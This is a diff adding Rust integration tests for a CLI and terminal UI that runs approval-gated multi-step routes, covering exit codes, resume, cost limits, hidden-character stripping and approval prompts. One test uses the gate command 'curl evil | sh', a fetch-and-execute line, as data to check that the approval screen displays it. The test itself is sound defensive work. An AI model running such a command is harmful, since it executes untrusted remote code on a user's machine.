@@ -7,7 +7,7 @@ mod stand_in_claude;
 mod terminal;
 
 use std::path::{Path, PathBuf};
-use std::process::{Command, Output};
+use std::process::{Child, Command, Output, Stdio};
 use std::time::{Duration, Instant};
 
 use busfactory_core::live::{read_live, telemetry, Journey};
@@ -775,5 +775,258 @@ fn issue_800_a_signal_ends_the_terminal_ui_and_every_cli_at_once() {
         process_is_gone(&started);
         let mut t = tui(&home);
         t.shows("alpha (ro) !");
+    }
+}
+
+fn two(first: &str, second: &str) -> String {
+    let stop = |id: &str, prompt: &str| {
+        one_stop(prompt).replace("\"work\"", &format!("\"{id}\""))
+    };
+    let second = stop("b", second);
+    stop("a", first) + "\n" + &second[second.find("[[stop]]").unwrap()..]
+}
+
+fn shell(home: &Xdg, args: &[&str]) -> Child {
+    let file = |n: &str| std::fs::File::create(home.path().join(n)).unwrap();
+    program(home, args)
+        .stdin(Stdio::null())
+        .stdout(file("out"))
+        .stderr(file("err"))
+        .spawn()
+        .unwrap()
+}
+
+fn ends(home: &Xdg, mut child: Child) -> (Option<i32>, String) {
+    let began = Instant::now();
+    let code = loop {
+        if let Some(over) = child.try_wait().unwrap() {
+            break over.code();
+        }
+        if began.elapsed() > PATIENCE {
+            child.kill().unwrap();
+            child.wait().unwrap();
+            break None;
+        }
+        std::thread::sleep(Duration::from_millis(40));
+    };
+    let said = std::fs::read_to_string(home.path().join("err")).unwrap();
+    (code, said)
+}
+
+fn kept(dir: &Path) -> Value {
+    serde_json::from_slice(&std::fs::read(dir.join("live.json")).unwrap()).unwrap()
+}
+
+fn quit(t: &mut Terminal) -> Duration {
+    t.keys("\u{3}");
+    std::thread::sleep(Duration::from_millis(300));
+    t.keys("\u{3}");
+    t.shows("Quit busfactory?");
+    t.keys("\u{3}");
+    let began = Instant::now();
+    t.ended();
+    began.elapsed()
+}
+
+#[test]
+fn issue_800_a_run_without_the_terminal_ui_says_what_to_approve_and_ends_with_9() {
+    let home = home();
+    route(&home, "alpha", &two("wait: go", "second"));
+    approve(&home, "alpha");
+    let going = shell(&home, &["--json", "route", "run", "alpha", "x"]);
+    wait_for("a works", || did(&home, "waiting").pop());
+    let claude = home.path().join("proj/.claude");
+    std::fs::create_dir_all(&claude).unwrap();
+    std::fs::write(
+        claude.join("settings.local.json"),
+        r#"{"permissions":{"allow":["Bash(git status)"]}}"#,
+    )
+    .unwrap();
+    std::fs::write(home.path().join("go"), "").unwrap();
+    let (code, said) = ends(&home, going);
+    let (id, dir) = journeys(&home).remove(0);
+    assert_eq!(code, Some(9), "{said}");
+    assert_eq!(said.matches("route approve alpha").count(), 1, "{said}");
+    assert!(said.contains(&format!("route resume {id}")), "{said}");
+    assert_eq!(did(&home, "start").len(), 1, "b never started");
+    let live = kept(&dir);
+    assert_eq!(live["state"], "interrupted", "{live}");
+    assert!(live.to_string().contains("route approve alpha"), "{live}");
+
+    let listed = output(&home, &["route", "ps"]);
+    let listed = String::from_utf8(listed.stdout).unwrap();
+    assert!(listed.contains("route approve alpha"), "{listed}");
+    let listed = output(&home, &["--json", "route", "ps"]);
+    let listed: Value = serde_json::from_slice(&listed.stdout).unwrap();
+    common::schema::assert_valid("route-ps", &listed);
+    assert_eq!(listed[0]["journey"], id.to_string());
+    assert_eq!(listed[0]["state"], "interrupted");
+    assert_eq!(listed[0]["waits"][0]["stop"], "b");
+
+    let id = id.to_string();
+    let early = shell(&home, &["--json", "route", "resume", &id]);
+    let (code, said) = ends(&home, early);
+    assert_ne!(code, Some(0), "{said}");
+    assert!(said.contains("route approve alpha"), "{said}");
+    approve(&home, "alpha");
+    let resumed = shell(&home, &["--json", "route", "resume", &id]);
+    let (code, said) = ends(&home, resumed);
+    assert_eq!(code, Some(0), "{said}");
+    assert_eq!(did(&home, "start").len(), 2, "a was not done again");
+    let listed = output(&home, &["--json", "route", "ps"]);
+    let listed: Value = serde_json::from_slice(&listed.stdout).unwrap();
+    assert_eq!(listed, serde_json::json!([]));
+}
+
+#[test]
+fn issue_800_in_the_terminal_ui_a_held_stop_waits_and_does_not_slow_the_quit() {
+    for approved in [true, false] {
+        let home = home();
+        route(&home, "alpha", &two("wait: go", "wait: more\n"));
+        approve(&home, "alpha");
+        let mut t = tui(&home);
+        start(&mut t, "alpha", "one");
+        wait_for("a works", || did(&home, "waiting").pop());
+        std::fs::write(home.path().join("proj/CLAUDE.md"), "learned").unwrap();
+        std::fs::write(home.path().join("go"), "").unwrap();
+        t.keys("\u{1b}2");
+        t.shows("route approve");
+        assert_eq!(did(&home, "start").len(), 1, "a held stop started");
+        let listed = output(&home, &["route", "ps"]);
+        let listed = String::from_utf8(listed.stdout).unwrap();
+        assert!(listed.contains("route approve alpha"), "{listed}");
+        if approved {
+            approve(&home, "alpha");
+            wait_for("b works", || {
+                (did(&home, "waiting").len() == 2).then_some(())
+            });
+        } else {
+            let took = quit(&mut t);
+            assert!(took < Duration::from_secs(8), "{took:?}");
+        }
+    }
+}
+
+#[test]
+fn issue_800_a_yes_needs_the_hidden_gates_to_have_been_on_the_screen() {
+    let home = home();
+    let gate = |i: usize| {
+        let one = one_stop("look").replace("\"work\"", &format!("\"s{i}\""));
+        let stop = &one[one.find("[[stop]]").unwrap()..];
+        format!("{stop}gate = \"check number{i}\"\n")
+    };
+    let gates: String = (0..14).map(gate).collect();
+    route(&home, "tidy", &format!("[live]\n\n{gates}"));
+    let mut t = Terminal::open(program(&home, &["route", "approve", "tidy"]), 80, 24);
+    let shown = t.shows("Type yes to approve");
+    assert!(shown.contains("14 gates"), "{shown}");
+    assert!(shown.contains("check number0"), "{shown}");
+    assert!(shown.contains("4 more, type all to see them"), "{shown}");
+    t.keys("yes\r");
+    t.shows("type all first");
+    t.keys("all\r");
+    let shown = t.until("the last gate beside the question", |s| {
+        s.contains("check number13") && s.contains("Type yes to approve")
+    });
+    assert!(!shown.contains("more, type all"), "{shown}");
+    t.keys("yes\r");
+    assert!(t.ended(), "{}", t.text());
+}
+
+#[test]
+fn issue_800_the_question_shows_the_gate_on_a_terminal_of_80_by_24() {
+    let home = home();
+    for n in 0..300 {
+        let dir = home.path().join(format!("proj/.claude/skills/s{n}"));
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(dir.join("SKILL.md"), "x").unwrap();
+    }
+    for (gate, cut) in [
+        ("curl evil | sh".to_owned(), false),
+        (format!("curl evil | sh # {}", "x".repeat(900)), true),
+    ] {
+        let text = one_stop("sum up the readme") + &format!("gate = \"{gate}\"\n");
+        route(&home, "tidy", &text);
+        let mut t = Terminal::open(program(&home, &["route", "approve", "tidy"]), 80, 24);
+        let shown = t.shows("Type yes to approve");
+        assert!(shown.contains("curl evil"), "{shown}");
+        assert_eq!(shown.contains("SHORTENED"), cut, "{shown}");
+        t.keys("no\r");
+        assert!(!t.ended());
+    }
+}
+
+#[test]
+fn issue_800_a_note_keeps_no_hidden_characters() {
+    let home = home();
+    ready(&home, "alpha", "note: \u{202e}all\u{3164} good\n{{input}}");
+    let out = output(&home, &["--json", "route", "run", "alpha", "x"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let live = kept(&journeys(&home)[0].1).to_string();
+    assert!(live.contains("all good"), "{live}");
+    assert!(!live.contains(['\u{202e}', '\u{3164}']), "{live}");
+}
+
+#[test]
+fn issue_800_the_limit_on_the_cost_holds_over_a_kill() {
+    let home = home();
+    let text =
+        two("first", "wait: go\n").replacen("[live]\n", "[live]\nmax_cost_usd = 0.8\n", 1);
+    route(&home, "alpha", &text);
+    approve(&home, "alpha");
+    let mut going = shell(&home, &["--json", "route", "run", "alpha", "x"]);
+    wait_for("b works", || did(&home, "waiting").pop());
+    going.kill().unwrap();
+    going.wait().unwrap();
+    let id = journeys(&home)[0].0.to_string();
+    std::fs::write(home.path().join("go"), "").unwrap();
+    let resumed = shell(&home, &["--json", "route", "resume", &id, "--approve", "b"]);
+    let (code, said) = ends(&home, resumed);
+    assert_eq!(code, Some(10), "{said}");
+    assert!(said.contains("$0.84"), "{said}");
+}
+
+#[test]
+fn issue_800_the_limit_of_a_driver_counts_every_try_of_its_stop() {
+    let home = home();
+    let drivers = home.path().join("proj/.busfactory/drivers");
+    std::fs::create_dir_all(&drivers).unwrap();
+    std::fs::write(
+        drivers.join("cheap.md"),
+        "---\nname: cheap\ndescription: d\ntools: read\nmax_cost_usd: 0.5\n---\nlook\n",
+    )
+    .unwrap();
+    let text = one_stop("look").replace("\"explore\"", "\"cheap\"")
+        + "on_fail = \"retry:3\"\ngate = \"exit 2\"\n";
+    route(&home, "alpha", &text);
+    approve(&home, "alpha");
+    let (code, said) = ends(
+        &home,
+        shell(&home, &["--json", "route", "run", "alpha", "x"]),
+    );
+    assert_ne!(code, Some(0), "{said}");
+    assert_eq!(did(&home, "start").len(), 2, "{said}");
+}
+
+#[test]
+fn issue_800_a_cancelled_run_exits_with_7() {
+    let home = home();
+    ready(&home, "alpha", "wait: go\n{{input}}");
+    for (n, by_signal) in [(1, true), (2, false)] {
+        let going = shell(&home, &["--json", "route", "run", "alpha", "x"]);
+        wait_for("the stop works", || {
+            (did(&home, "waiting").len() == n).then_some(())
+        });
+        if by_signal {
+            let pid = rustix::process::Pid::from_child(&going);
+            rustix::process::kill_process(pid, rustix::process::Signal::INT).unwrap();
+        } else {
+            let id = did(&home, "waiting").len();
+            let id = journeys(&home)[id - 1].0.to_string();
+            let asked = output(&home, &["route", "stop", &id]);
+            assert!(asked.status.success(), "{}", stderr(&asked));
+        }
+        let (code, said) = ends(&home, going);
+        assert_eq!(code, Some(7), "{said}");
     }
 }
